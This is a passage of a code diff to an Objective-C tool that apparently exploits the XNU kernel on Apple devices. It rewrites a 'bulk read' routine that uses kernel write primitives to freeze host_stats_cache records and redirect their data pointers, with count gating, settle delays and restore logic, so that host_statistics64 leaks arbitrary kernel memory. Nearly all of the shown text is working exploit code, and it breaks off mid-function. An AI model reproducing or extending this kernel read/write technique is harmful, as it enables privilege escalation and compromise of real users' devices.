@@ -100,6 +100,17 @@ static const NSUInteger kBulkReadWindowLimit = 262144;
 static const NSUInteger kBulkReadPollLimit = 524288;
 static const uint64_t kBulkReadSessionLimitMilliseconds =
     30ULL * 60ULL * 1000ULL;
+
+// struct host_stats_cache layout in XNU (one 0x28-byte record per host
+// statistics flavor).  The bulk session freezes one record and uses its data
+// pointer as a 16-byte read window.  A second record (the acknowledgement
+// cache) is aimed at the primary record so every field can be observed.
+static const uint64_t kHostStatsLastAccessOffset = 0x00ULL;
+static const uint64_t kHostStatsCurrentOffset = 0x08ULL;
+static const uint64_t kHostStatsMaxRequestsOffset = 0x10ULL;
+static const uint64_t kHostStatsDataOffset = 0x18ULL;
+static const uint64_t kHostStatsCountOffset = 0x20ULL;
+static const uint64_t kHostStatsRecordSize = 0x28ULL;
 static const size_t kObservedWriteBufferLimit = 1U << 20;
 
 // The H18 carrier has one native subtype-2 type-1 descriptor in each
@@ -879,11 +890,32 @@ static BOOL RelayBytesEqual(NSData *left, NSData *right,
                     forceExact:(BOOL)forceExact
                          phase:(NSString *)phase
                          error:(NSError **)error;
-- (BOOL)copyBulkReadAcknowledgedPointer:(uint64_t *)value
-                                  error:(NSError **)error;
+- (BOOL)copyBulkReadAckSnapshot:(uint8_t *)record
+                          error:(NSError **)error;
+- (BOOL)waitForBulkReadAckSnapshot:(uint8_t *)record
+                         timeoutMs:(uint64_t)timeoutMs
+                             phase:(NSString *)phase
+                             error:(NSError **)error;
+- (BOOL)zeroHostStatsCount:(uint64_t)recordBase
+                     error:(NSError **)error;
+- (BOOL)restoreHostStatsCount:(uint64_t)recordBase
+                        count:(uint32_t)count
+                        error:(NSError **)error;
+- (BOOL)waitForBulkReadPrimaryPointer:(uint64_t)wantPointer
+                         checkPointer:(BOOL)checkPointer
+                            wantCount:(uint32_t)wantCount
+                           checkCount:(BOOL)checkCount
+                            timeoutMs:(uint64_t)timeoutMs
+                                phase:(NSString *)phase
+                                error:(NSError **)error;
 - (BOOL)waitForBulkReadDataPointer:(uint64_t)value
                              phase:(NSString *)phase
                              error:(NSError **)error;
+- (BOOL)restoreHostStatsRecordWithoutObserver:(uint64_t)recordBase
+                                     original:(uint64_t)originalPointer
+                                        count:(uint32_t)count
+                                        phase:(NSString *)phase
+                                        error:(NSError **)error;
 - (BOOL)waitForBulkReadValue:(uint64_t)value
                    atAddress:(uint64_t)address
                        phase:(NSString *)phase
@@ -3986,10 +4018,10 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     uint64_t originalData = 0;
     uint64_t ackControl = 0;
     uint64_t ackOriginalData = 0;
-    uint64_t primaryPointerField = 0;
     uint64_t imageEnd = 0;
     uint64_t originalEnd = 0;
     uint64_t ackOriginalEnd = 0;
+    uint64_t recordEnd = 0;
     const size_t windowSize =
         (size_t)_profile->bulkReadCount * sizeof(uint32_t);
     const size_t ackWindowSize =
@@ -4016,7 +4048,8 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                                self.slide, &ackControl) ||
         __builtin_add_overflow(_profile->bulkReadAckDataBase,
                                self.slide, &ackOriginalData) ||
-        __builtin_add_overflow(control, 0x18ULL, &primaryPointerField) ||
+        __builtin_add_overflow(control, (uint64_t)ackWindowSize,
+                               &recordEnd) ||
         __builtin_add_overflow(self.runtimeKernelBase, _profile->imageSize,
                                &imageEnd) ||
         __builtin_add_overflow(originalData, windowSize, &originalEnd) ||
@@ -4027,8 +4060,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         ackControl < self.runtimeKernelBase || ackControl + 0x28 > imageEnd ||
         ackOriginalData < self.runtimeKernelBase || ackOriginalEnd > imageEnd ||
         ackControl == control || ackOriginalData == originalData ||
-        primaryPointerField < self.runtimeKernelBase ||
-        primaryPointerField + ackWindowSize > imageEnd) {
+        recordEnd > imageEnd) {
         return [self fail:@"bulk cache address invariant failed"
                          code:84 error:error];
     }
@@ -4071,91 +4103,74 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     _bulkReadSessionStartTicks = mach_absolute_time();
 
     NSError *ackError = nil;
-    BOOL freezeAckLast = [self write64MaxAtAddress:ackControl
-                                             value:UINT64_MAX
-                                             error:&ackError];
+    NSError *freezeError = nil;
+    // Freeze both cache records with monotonic max writes before any pointer
+    // work: last_access = UINT64_MAX keeps rate_limit_host_statistics() on the
+    // cached path, and current_requests > max_requests keeps get_cached_info()
+    // active.  Neither store can clear a field another caller reads.
+    BOOL freezeAckLast = [self write64MaxAtAddress:
+        ackControl + kHostStatsLastAccessOffset
+                                               value:UINT64_MAX
+                                               error:&ackError];
     BOOL freezeAckCurrent = freezeAckLast &&
-        [self write64MaxAtAddress:ackControl + 8 value:0x100
-                            error:&ackError];
-    NSData *ackFrozen = freezeAckCurrent ? HostStatisticsCacheCopy(
-        _profile->bulkReadAckFlavor, _profile->bulkReadAckCount, 1,
-        &hostReturn, &hostCount) : nil;
-    if (!ackFrozen || ackFrozen.length != ackWindowSize) {
+        [self write64MaxAtAddress:ackControl + kHostStatsCurrentOffset
+                            value:0x100 error:&ackError];
+    BOOL freezeLast = freezeAckCurrent &&
+        [self write64MaxAtAddress:control + kHostStatsLastAccessOffset
+                            value:UINT64_MAX error:&freezeError];
+    BOOL freezeCurrent = freezeLast &&
+        [self write64MaxAtAddress:control + kHostStatsCurrentOffset
+                            value:0x100 error:&freezeError];
+    if (!freezeCurrent) {
         NSError *cleanupError = nil;
         BOOL cleaned = [self endBulkReadSessionWithError:&cleanupError];
+        NSError *cause = ackError ?: freezeError;
         return [self fail:[NSString stringWithFormat:
-            @"bulk acknowledgement-cache freeze failed: %@; "
-             "kr=0x%x count=%u cleanup=%@%@",
-            ackError.localizedDescription ?: @"unknown", hostReturn,
-            hostCount, cleaned ? @"PASS" : @"FAIL",
+            @"bulk cache freeze failed: %@; cleanup=%@%@",
+            cause.localizedDescription ?: @"unknown",
+            cleaned ? @"PASS" : @"FAIL",
             cleanupError ? [NSString stringWithFormat:@" (%@)",
                 cleanupError.localizedDescription] : @""]
                          code:84 error:error];
     }
 
-    _bulkReadAckPointerUncertain = YES;
+    // Aim the acknowledgement cache at the whole primary record, not only at
+    // its data field, so one flavour-5 copy returns last_access,
+    // current_requests, max_requests, data and count together.
+    //
+    // This redirect is a zero+max pair, so first set the acknowledgement
+    // count to zero: get_cached_info() and cache_host_statistics() then copy
+    // zero bytes and no flavour-5 caller can read through the cleared pointer.
     KRWModelLoadResult *ackZeroResult = nil;
     KRWModelLoadResult *ackMaxResult = nil;
-    BOOL redirected = NO;
-    if (UsesComposedExactWrite(_profile) && _profile->zeroMapCount == 1) {
-        // H12's carrier returns only after both stores are visible, so its
-        // successful zero load can be released as soon as the cache confirms
-        // the final pointer.
-        redirected = [self bootstrapWrite64AtAddress:ackControl + 0x18
-                                               value:primaryPointerField
-                                      zeroLoadResult:&ackZeroResult
-                                       maxLoadResult:&ackMaxResult
-                                               error:&ackError];
-    } else {
-        // H18 must retain its bounded settle here: this cache cannot safely
-        // observe its own temporarily zero pointer. iPad uses direct exact.
-        redirected = [self write64AtAddress:ackControl + 0x18
-                                      value:primaryPointerField
-                                      error:&ackError];
-    }
-    uint64_t observedPointer = 0;
+    _bulkReadAckPointerUncertain = YES;
+    BOOL ackGated = !UsesComposedExactWrite(_profile) ||
+        [self zeroHostStatsCount:ackControl error:&ackError];
+    BOOL redirected = ackGated;
     if (redirected) {
-        _bulkReadAckCurrentData = primaryPointerField;
-        _bulkReadAckPointerUncertain = NO;
-        redirected = [self copyBulkReadAcknowledgedPointer:&observedPointer
-                                                     error:&ackError];
-        if (redirected && observedPointer != originalData) {
-            // A previously interrupted session (or a different kernel state)
-            // can leave the primary cache pointed somewhere other than the
-            // profile's data base.  Adopt the observed pointer as this
-            // session's baseline: every read retargets it before a copyout
-            // and teardown restores this observed value, so nothing depends
-            // on the profile value matching the live kernel state.
-            uint64_t observedEnd = 0;
-            BOOL adoptable =
-                IsCanonicalKernelAddress(observedPointer) &&
-                !__builtin_add_overflow(observedPointer,
-                                        (uint64_t)windowSize - 1,
-                                        &observedEnd) &&
-                IsCanonicalKernelAddress(observedEnd);
-            if (adoptable) {
-                [self emit:[NSString stringWithFormat:
-                    @"KBULK ADOPT primary=%@ expected=%@",
-                    Hex64(observedPointer), Hex64(originalData)]];
-                originalData = observedPointer;
-                _bulkReadOriginalData = originalData;
-                _bulkReadCurrentData = originalData;
-            } else {
-                redirected = NO;
-                ackError = [NSError errorWithDomain:KRWErrorDomain code:84
-                    userInfo:@{NSLocalizedDescriptionKey:
-                        [NSString stringWithFormat:
-                            @"acknowledgement cache observed %@ instead of %@",
-                            Hex64(observedPointer), Hex64(originalData)]}];
+        if (UsesComposedExactWrite(_profile)) {
+            redirected = [self bootstrapWrite64AtAddress:
+                ackControl + kHostStatsDataOffset value:control
+                                          zeroLoadResult:&ackZeroResult
+                                           maxLoadResult:&ackMaxResult
+                                                   error:&ackError];
+            if (redirected && _profile->zeroMapCount == 2) {
+                // H18's max carrier can return before its store is visible.
+                // Keep count at zero for the measured visibility bound, then
+                // publish count again with the monotonic max carrier.
+                usleep(1200 * 1000);
+                [self emit:@"KBULK ACK_REDIRECT_SETTLE ms=1200"];
             }
+        } else {
+            redirected = [self write64AtAddress:
+                ackControl + kHostStatsDataOffset value:control
+                                               error:&ackError];
         }
-        if (!redirected && !ackError) {
-            ackError = [NSError errorWithDomain:KRWErrorDomain code:84
-                userInfo:@{NSLocalizedDescriptionKey:
-                    [NSString stringWithFormat:
-                        @"acknowledgement cache observed %@ instead of %@",
-                        Hex64(observedPointer), Hex64(originalData)]}];
-        }
+    }
+    if (redirected && UsesComposedExactWrite(_profile)) {
+        redirected = [self restoreHostStatsCount:ackControl
+                                           count:_profile->bulkReadAckCount
+                                           error:&ackError];
     }
     if (!redirected) {
         NSError *cleanupError = nil;
@@ -4168,62 +4183,131 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                 cleanupError.localizedDescription] : @""]
                          code:84 error:error];
     }
-    [self releaseObservedLoadResult:ackZeroResult phase:@"ack-pointer-zero"];
-    [self releaseObservedLoadResult:ackMaxResult phase:@"ack-pointer-max"];
-    _bulkReadAckReady = YES;
-    [self emit:[NSString stringWithFormat:
-        @"KBULK ACK_READY control=%@ data=%@ observes=%@ flavor=%u count=%u",
-        Hex64(ackControl), Hex64(ackOriginalData),
-        Hex64(primaryPointerField), _profile->bulkReadAckFlavor,
-        _profile->bulkReadAckCount]];
+    _bulkReadAckCurrentData = control;
+    _bulkReadAckPointerUncertain = NO;
 
-    NSError *freezeError = nil;
-    BOOL freezeLast = [self write64MaxAtAddress:control
-                                          value:UINT64_MAX
-                                          error:&freezeError];
-    BOOL freezeCurrent = freezeLast &&
-        [self write64MaxAtAddress:control + 8 value:0x100
-                            error:&freezeError];
-    if (!freezeCurrent) {
+    // Wait until the acknowledgement count is visible again.  The snapshot
+    // then carries the primary record fields, so the freeze and the pointer
+    // are verified instead of assumed.
+    uint8_t record[kHostVMInfo64Count * sizeof(uint32_t)];
+    if (![self waitForBulkReadAckSnapshot:record timeoutMs:1500
+                                    phase:@"ack-ready" error:&ackError]) {
         NSError *cleanupError = nil;
         BOOL cleaned = [self endBulkReadSessionWithError:&cleanupError];
         return [self fail:[NSString stringWithFormat:
-            @"bulk primary-cache freeze failed: %@; cleanup=%@%@",
-            freezeError.localizedDescription ?: @"unknown",
+            @"bulk acknowledgement-cache read failed: %@; cleanup=%@%@",
+            ackError.localizedDescription ?: @"unknown",
             cleaned ? @"PASS" : @"FAIL",
             cleanupError ? [NSString stringWithFormat:@" (%@)",
                 cleanupError.localizedDescription] : @""]
                          code:84 error:error];
     }
-    NSData *frozen = HostStatisticsCacheCopy(
-        _profile->bulkReadFlavor, _profile->bulkReadCount, 1,
-        &hostReturn, &hostCount);
-    if (!frozen || frozen.length != windowSize) {
+    [self releaseObservedLoadResult:ackZeroResult phase:@"ack-pointer-zero"];
+    [self releaseObservedLoadResult:ackMaxResult phase:@"ack-pointer-max"];
+
+    uint64_t observedPointer = 0;
+    uint64_t seenLastAccess = 0;
+    uint64_t seenCurrent = 0;
+    uint64_t seenMax = 0;
+    uint32_t seenCount = 0;
+    BOOL recordOK = NO;
+    uint64_t verifyStart = mach_absolute_time();
+    while (1) {
+        memcpy(&seenLastAccess, record + kHostStatsLastAccessOffset,
+               sizeof(seenLastAccess));
+        memcpy(&seenCurrent, record + kHostStatsCurrentOffset,
+               sizeof(seenCurrent));
+        memcpy(&seenMax, record + kHostStatsMaxRequestsOffset,
+               sizeof(seenMax));
+        memcpy(&observedPointer, record + kHostStatsDataOffset,
+               sizeof(observedPointer));
+        memcpy(&seenCount, record + kHostStatsCountOffset,
+               sizeof(seenCount));
+        if (seenLastAccess == UINT64_MAX &&
+            seenCurrent > seenMax &&
+            seenCount == _profile->bulkReadCount) {
+            recordOK = YES;
+            break;
+        }
+        if (ElapsedMilliseconds(verifyStart) > 1500) break;
+        usleep(1000);
+        if (![self copyBulkReadAckSnapshot:record error:&ackError]) break;
+    }
+    if (!recordOK) {
         NSError *cleanupError = nil;
         BOOL cleaned = [self endBulkReadSessionWithError:&cleanupError];
         return [self fail:[NSString stringWithFormat:
-            @"bulk frozen-cache check failed kr=0x%x count=%u; cleanup=%@%@",
-            hostReturn, hostCount, cleaned ? @"PASS" : @"FAIL",
+            @"bulk primary-record check failed last=0x%llx current=0x%llx "
+             "max=0x%llx count=%u data=%@; cleanup=%@%@",
+            seenLastAccess, seenCurrent, seenMax, seenCount,
+            Hex64(observedPointer), cleaned ? @"PASS" : @"FAIL",
             cleanupError ? [NSString stringWithFormat:@" (%@)",
                 cleanupError.localizedDescription] : @""]
                          code:84 error:error];
     }
+    if (observedPointer != originalData) {
+        // A previously interrupted session (or a different kernel state) can
+        // leave the primary cache pointed somewhere other than the profile's
+        // data base.  Adopt the observed pointer as this session's baseline:
+        // every read retargets it before a copyout and teardown restores this
+        // observed value, so nothing depends on the profile value matching
+        // the live kernel state.
+        uint64_t observedEnd = 0;
+        BOOL adoptable = IsCanonicalKernelAddress(observedPointer) &&
+            !__builtin_add_overflow(observedPointer,
+                                    (uint64_t)windowSize - 1,
+                                    &observedEnd) &&
+            IsCanonicalKernelAddress(observedEnd);
+        if (!adoptable) {
+            NSError *cleanupError = nil;
+            BOOL cleaned = [self endBulkReadSessionWithError:&cleanupError];
+            return [self fail:[NSString stringWithFormat:
+                @"bulk primary pointer %@ is not adoptable; cleanup=%@%@",
+                Hex64(observedPointer), cleaned ? @"PASS" : @"FAIL",
+                cleanupError ? [NSString stringWithFormat:@" (%@)",
+                    cleanupError.localizedDescription] : @""]
+                             code:84 error:error];
+        }
+        [self emit:[NSString stringWithFormat:
+            @"KBULK ADOPT primary=%@ expected=%@",
+            Hex64(observedPointer), Hex64(originalData)]];
+        originalData = observedPointer;
+        _bulkReadOriginalData = originalData;
+        _bulkReadCurrentData = originalData;
+    }
 
+    _bulkReadAckReady = YES;
     [self emit:[NSString stringWithFormat:
-        @"KBULK BEGIN control=%@ data=%@ flavor=%u count=%u window=0x%lx ack=1",
+        @"KBULK ACK_READY control=%@ data=%@ observes=%@ flavor=%u count=%u "
+         "count_gate=1",
+        Hex64(ackControl), Hex64(ackOriginalData), Hex64(control),
+        _profile->bulkReadAckFlavor, _profile->bulkReadAckCount]];
+    [self emit:[NSString stringWithFormat:
+        @"KBULK BEGIN control=%@ data=%@ flavor=%u count=%u window=0x%lx ack=1 "
+         "last=0x%llx current=0x%llx max=0x%llx",
         Hex64(control), Hex64(originalData), _profile->bulkReadFlavor,
-        _profile->bulkReadCount, (unsigned long)windowSize]];
+        _profile->bulkReadCount, (unsigned long)windowSize,
+        seenLastAccess, seenCurrent, seenMax]];
     [_transport beginBufferedJournal];
     _bulkReadBufferedLogging = YES;
     return YES;
 }
 
-- (BOOL)copyBulkReadAcknowledgedPointer:(uint64_t *)value
-                                  error:(NSError **)error {
+// Read the acknowledgement cache.  Its data pointer is aimed at the primary
+// host_stats_cache record, so one flavour-5 copy returns the primary record:
+// last_access, current_requests, max_requests, data and count together.
+- (BOOL)copyBulkReadAckSnapshot:(uint8_t *)record
+                          error:(NSError **)error {
     if (!_bulkReadSessionActive || _bulkReadAckControl == 0 ||
         _profile->bulkReadAckFlavor == 0 ||
         _profile->bulkReadAckCount == 0) {
         return [self fail:@"bulk acknowledgement requested without a cache"
+                         code:85 error:error];
+    }
+    const size_t ackWindowSize =
+        (size_t)_profile->bulkReadAckCount * sizeof(uint32_t);
+    if (!record || ackWindowSize < kHostStatsRecordSize) {
+        return [self fail:@"bulk acknowledgement record is too small"
                          code:85 error:error];
     }
     if (_bulkReadPointerPollCount >= kBulkReadPollLimit) {
@@ -4236,45 +4320,191 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         _profile->bulkReadAckFlavor, _profile->bulkReadAckCount, 1,
         &hostReturn, &hostCount);
     ++_bulkReadPointerPollCount;
-    if (!snapshot || snapshot.length < sizeof(uint64_t)) {
+    if (!snapshot || snapshot.length < (NSUInteger)ackWindowSize) {
         return [self fail:[NSString stringWithFormat:
             @"bulk acknowledgement copy failed kr=0x%x count=%u",
             hostReturn, hostCount] code:85 error:error];
     }
-    uint64_t observed = 0;
-    memcpy(&observed, snapshot.bytes, sizeof(observed));
-    if (value) *value = observed;
+    memcpy(record, snapshot.bytes, ackWindowSize);
     return YES;
 }
 
-- (BOOL)waitForBulkReadDataPointer:(uint64_t)value
+// Poll until the acknowledgement count is published again.  While count is
+// zero host_statistics64 returns KERN_SUCCESS with count = 0; that is the
+// expected gated state, not an error.
+- (BOOL)waitForBulkReadAckSnapshot:(uint8_t *)record
+                         timeoutMs:(uint64_t)timeoutMs
                              phase:(NSString *)phase
                              error:(NSError **)error {
+    if (!_bulkReadSessionActive || _bulkReadAckControl == 0 ||
+        _profile->bulkReadAckFlavor == 0 ||
+        _profile->bulkReadAckCount == 0) {
+        return [self fail:@"bulk acknowledgement requested without a cache"
+                         code:85 error:error];
+    }
+    const size_t ackWindowSize =
+        (size_t)_profile->bulkReadAckCount * sizeof(uint32_t);
     uint64_t start = mach_absolute_time();
-    uint64_t observed = 0;
+    kern_return_t hostReturn = KERN_FAILURE;
+    mach_msg_type_number_t hostCount = 0;
     NSUInteger polls = 0;
-    while (ElapsedMilliseconds(start) <= 1500) {
+    while (1) {
+        if (_bulkReadPointerPollCount >= kBulkReadPollLimit) {
+            return [self fail:@"bulk acknowledgement poll limit reached"
+                             code:85 error:error];
+        }
+        uint32_t words[kHostVMInfo64Count] = {0};
+        hostCount = 0;
+        hostReturn = HostStatisticsFill(
+            _profile->bulkReadAckFlavor, _profile->bulkReadAckCount, 1,
+            words, &hostCount);
+        ++_bulkReadPointerPollCount;
+        ++polls;
+        if (hostReturn == KERN_SUCCESS &&
+            hostCount == _profile->bulkReadAckCount) {
+            memcpy(record, words, ackWindowSize);
+            [self emit:[NSString stringWithFormat:
+                @"KBULK ACK_SNAPSHOT phase=%@ polls=%lu elapsed_ms=%llu",
+                phase ?: @"ack", (unsigned long)polls,
+                ElapsedMilliseconds(start)]];
+            return YES;
+        }
+        if (ElapsedMilliseconds(start) > timeoutMs) break;
+        usleep(1000);
+    }
+    return [self fail:[NSString stringWithFormat:
+        @"bulk acknowledgement cache not ready kr=0x%x count=%u",
+        hostReturn, hostCount] code:85 error:error];
+}
+
+// The host_stats_cache count field is the gate for pointer rewrites.  With
+// count = 0, get_cached_info() and cache_host_statistics() copy zero bytes, so
+// no other host_statistics caller can read through a cleared data pointer.
+// H18's zero carrier stores an exact zero; H12 uses its direct exact-zero
+// route because its native zero graph can republish parser residue.
+- (BOOL)zeroHostStatsCount:(uint64_t)recordBase error:(NSError **)error {
+    if (UsesComposedExactWrite(_profile) && _profile->zeroMapCount == 1) {
+        return [self write64AtAddress:recordBase + kHostStatsCountOffset
+                                value:0 error:error];
+    }
+    return [self zero64AtAddress:recordBase + kHostStatsCountOffset
+                            error:error];
+}
+
+// Publish count again with the monotonic max carrier: max(0, count) = count,
+// so the field is never cleared on the way from zero back to count.
+- (BOOL)restoreHostStatsCount:(uint64_t)recordBase
+                        count:(uint32_t)count
+                        error:(NSError **)error {
+    return [self write64MaxAtAddress:recordBase + kHostStatsCountOffset
+                               value:count error:error];
+}
+
+- (BOOL)waitForBulkReadPrimaryPointer:(uint64_t)wantPointer
+                         checkPointer:(BOOL)checkPointer
+                            wantCount:(uint32_t)wantCount
+                           checkCount:(BOOL)checkCount
+                            timeoutMs:(uint64_t)timeoutMs
+                                phase:(NSString *)phase
+                                error:(NSError **)error {
+    uint64_t start = mach_absolute_time();
+    uint64_t observedPointer = 0;
+    uint32_t observedCount = 0;
+    NSUInteger polls = 0;
+    while (1) {
+        uint8_t record[kHostVMInfo64Count * sizeof(uint32_t)];
         NSError *pollError = nil;
-        if (![self copyBulkReadAcknowledgedPointer:&observed
-                                             error:&pollError]) {
+        if (![self copyBulkReadAckSnapshot:record error:&pollError]) {
             return [self fail:[NSString stringWithFormat:
                 @"bulk pointer acknowledgement failed: %@",
                 pollError.localizedDescription ?: @"unknown"]
                              code:85 error:error];
         }
+        memcpy(&observedPointer, record + kHostStatsDataOffset,
+               sizeof(observedPointer));
+        memcpy(&observedCount, record + kHostStatsCountOffset,
+               sizeof(observedCount));
         ++polls;
-        if (observed == value) {
+        BOOL pointerOK = !checkPointer || observedPointer == wantPointer;
+        BOOL countOK = !checkCount || observedCount == wantCount;
+        if (pointerOK && countOK) {
             [self emit:[NSString stringWithFormat:
-                @"KBULK ACK phase=%@ value=%@ polls=%lu elapsed_ms=%llu",
-                phase ?: @"retarget", Hex64(value), (unsigned long)polls,
+                @"KBULK ACK phase=%@ value=%@ observed=%@ count=%u polls=%lu "
+                 "elapsed_ms=%llu",
+                phase ?: @"retarget", Hex64(wantPointer),
+                Hex64(observedPointer), observedCount, (unsigned long)polls,
                 ElapsedMilliseconds(start)]];
             return YES;
         }
+        if (ElapsedMilliseconds(start) > timeoutMs) break;
         usleep(1000);
     }
     return [self fail:[NSString stringWithFormat:
-        @"bulk pointer acknowledgement timed out wanted=%@ observed=%@",
-        Hex64(value), Hex64(observed)] code:85 error:error];
+        @"bulk acknowledgement timed out wanted=%@ observed=%@ want_count=%u "
+         "count=%u",
+        Hex64(wantPointer), Hex64(observedPointer), wantCount,
+        observedCount] code:85 error:error];
+}
+
+- (BOOL)waitForBulkReadDataPointer:(uint64_t)value
+                             phase:(NSString *)phase
+                             error:(NSError **)error {
+    return [self waitForBulkReadPrimaryPointer:value checkPointer:YES
+                                      wantCount:0 checkCount:NO
+                                      timeoutMs:1500 phase:phase error:error];
+}
+
+// Restore one host_stats_cache record when no second cache can observe it
+// (a begin that failed before the acknowledgement cache was ready, or a
+// failed acknowledgement-based restore).  Count is held at zero while the
+// data pointer is rewritten, then published again before the record is
+// unfrozen.
+- (BOOL)restoreHostStatsRecordWithoutObserver:(uint64_t)recordBase
+                                     original:(uint64_t)originalPointer
+                                        count:(uint32_t)count
+                                        phase:(NSString *)phase
+                                        error:(NSError **)error {
+    if (recordBase == 0 || originalPointer == 0 || count == 0) {
+        return [self fail:@"bulk record restore received an empty record"
+                         code:86 error:error];
+    }
+    const BOOL composed = UsesComposedExactWrite(_profile);
+    const uint64_t dataField = recordBase + kHostStatsDataOffset;
+    NSError *localError = nil;
+    BOOL ok = !composed ||
+        [self zeroHostStatsCount:recordBase error:&localError];
+    if (ok) {
+        if (composed) {
+            ok = [self bootstrapWrite64AtAddress:dataField
+                                           value:originalPointer
+                                           error:&localError];
+        } else {
+            ok = [self write64AtAddress:dataField value:originalPointer
+                                  error:&localError];
+        }
+    }
+    if (ok && composed) {
+        if (_profile->zeroMapCount == 2) usleep(1200 * 1000);
+        ok = [self restoreHostStatsCount:recordBase count:count
+                                   error:&localError];
+    }
+    if (ok) {
+        ok = [self zero64AtAddress:recordBase + kHostStatsCurrentOffset
+                               error:&localError] &&
+             [self zero64AtAddress:recordBase + kHostStatsLastAccessOffset
+                               error:&localError];
+    }
+    if (!ok) {
+        return [self fail:[NSString stringWithFormat:
+            @"bulk %@ record restore failed: %@",
+            phase ?: @"cache", localError.localizedDescription ?: @"unknown"]
+                     code:86 error:error];
+    }
+    [self emit:[NSString stringWithFormat:
+        @"KBULK RECORD_RESTORE phase=%@ record=%@ data=%@ count=%u gated=%d",
+        phase ?: @"cache", Hex64(recordBase), Hex64(originalPointer), count,
+        composed]];
+    return YES;
 }
 
 - (void)releaseObservedLoadResult:(KRWModelLoadResult *)result
@@ -4303,38 +4533,71 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     }
 
     const uint64_t previous = _bulkReadCurrentData;
+    const uint64_t dataField = _bulkReadControl + kHostStatsDataOffset;
+    const BOOL composed = UsesComposedExactWrite(_profile);
     const BOOL monotonic = !forceExact && !_bulkReadPointerUncertain &&
         value > previous;
     _bulkReadPointerUncertain = YES;
     BOOL issued = NO;
+    BOOL gated = NO;
     NSString *route = nil;
     KRWModelLoadResult *zeroResult = nil;
     KRWModelLoadResult *maxResult = nil;
+    uint64_t waitStart = mach_absolute_time();
     if (monotonic) {
+        // A single unsigned-max store can only raise the pointer, so every
+        // concurrent caller keeps a valid pointer before, during and after.
         route = @"monotonic-max";
-        issued = [self write64MaxAtAddress:_bulkReadControl + 0x18
-                                     value:value loadResult:&maxResult
-                                     error:error];
-    } else if (UsesComposedExactWrite(_profile)) {
+        issued = [self write64MaxAtAddress:dataField value:value
+                                loadResult:&maxResult error:error];
+        if (issued) {
+            issued = [self waitForBulkReadDataPointer:value phase:phase
+                                                error:error];
+        }
+    } else if (composed) {
+        // A zero+max write leaves the field zero for the ANE store latency.
+        // Set count = 0 first: get_cached_info() and cache_host_statistics()
+        // then copy zero bytes, so no host_statistics caller can read through
+        // the cleared pointer.  Publish count again only after the ack cache
+        // proves the new pointer is visible.
         route = ComposedExactWriteRoute(_profile);
-        // The acknowledgement cache treats the pointer field as data, so it
-        // safely observes the zero+max pair without dereferencing the zero.
-        issued = [self bootstrapWrite64AtAddress:_bulkReadControl + 0x18
-                                           value:value
-                                  zeroLoadResult:&zeroResult
-                                   maxLoadResult:&maxResult
-                                           error:error];
+        gated = YES;
+        if ([self zeroHostStatsCount:_bulkReadControl error:error] &&
+            [self waitForBulkReadPrimaryPointer:0 checkPointer:NO
+                                      wantCount:0 checkCount:YES
+                                      timeoutMs:1500 phase:phase error:error]) {
+            issued = [self bootstrapWrite64AtAddress:dataField value:value
+                                      zeroLoadResult:&zeroResult
+                                       maxLoadResult:&maxResult
+                                               error:error];
+            if (issued) {
+                // The ack snapshot must see the new pointer while count is 0.
+                issued = [self waitForBulkReadPrimaryPointer:value
+                    checkPointer:YES wantCount:0 checkCount:YES
+                    timeoutMs:1500 phase:phase error:error];
+            }
+            if (issued) {
+                issued = [self restoreHostStatsCount:_bulkReadControl
+                                               count:_profile->bulkReadCount
+                                               error:error];
+            }
+            if (issued) {
+                // Count is visible again only together with the new pointer.
+                issued = [self waitForBulkReadPrimaryPointer:value
+                    checkPointer:YES wantCount:_profile->bulkReadCount
+                    checkCount:YES timeoutMs:1500 phase:phase error:error];
+            }
+        }
     } else {
         route = @"direct-exact";
-        issued = [self write64AtAddress:_bulkReadControl + 0x18
-                                  value:value error:error];
+        issued = [self write64AtAddress:dataField value:value error:error];
+        if (issued) {
+            issued = [self waitForBulkReadDataPointer:value phase:phase
+                                                error:error];
+        }
     }
     if (!issued) return NO;
 
-    uint64_t waitStart = mach_absolute_time();
-    if (![self waitForBulkReadDataPointer:value phase:phase error:error]) {
-        return NO;
-    }
     uint64_t settleMs = ElapsedMilliseconds(waitStart);
     [self releaseObservedLoadResult:zeroResult
                               phase:[NSString stringWithFormat:
@@ -4345,9 +4608,10 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     _bulkReadCurrentData = value;
     _bulkReadPointerUncertain = NO;
     [self emit:[NSString stringWithFormat:
-        @"KBULK POINTER phase=%@ from=%@ to=%@ route=%@ settle_ms=%llu ack=1",
+        @"KBULK POINTER phase=%@ from=%@ to=%@ route=%@ count_gate=%d "
+         "settle_ms=%llu ack=1",
         phase ?: @"retarget", Hex64(previous), Hex64(value), route,
-        settleMs]];
+        gated, settleMs]];
     return YES;
 }
 
@@ -5891,23 +6155,52 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     if (!_bulkReadSessionActive) return YES;
 
     if (!_bulkReadAckReady) {
-        // A begin that failed before the acknowledgement cache was ready
-        // leaves the session half configured, and the ordered restore path
-        // below cannot run without an acknowledged session.  Restore the
-        // primary data pointer directly and drop the session so every later
-        // read falls back to the sealed path instead of failing forever.
-        NSError *directError = nil;
-        BOOL directRestore = NO;
-        if (UsesComposedExactWrite(_profile) && _profile->zeroMapCount == 1) {
-            directRestore = [self bootstrapWrite64AtAddress:
-                _bulkReadControl + 0x18
-                                                   value:_bulkReadOriginalData
-                                                   error:&directError];
-        } else {
-            directRestore = [self write64MaxAtAddress:
-                _bulkReadControl + 0x18
-                                               value:_bulkReadOriginalData
-                                               error:&directError];
+        // A begin that failed before the acknowledgement cache was ready can
+        // leave either record half configured, and the acknowledgement cache
+        // cannot observe the primary one.  Restore each record with count = 0
+        // hiding any pointer rewrite, then publish count and unfreeze it.
+        NSError *restoreError = nil;
+        BOOL restored = YES;
+        if (_profile->zeroMapCount == 2) {
+            // Let any in-flight freeze or redirect max store land before the
+            // rearm zeroes, so a late store cannot freeze the record again.
+            usleep(1200 * 1000);
+        }
+        if (_bulkReadControl != 0) {
+            if (_bulkReadCurrentData == _bulkReadOriginalData &&
+                !_bulkReadPointerUncertain) {
+                BOOL ok =
+                    [self zero64AtAddress:
+                        _bulkReadControl + kHostStatsCurrentOffset
+                                   error:&restoreError] &&
+                    [self zero64AtAddress:
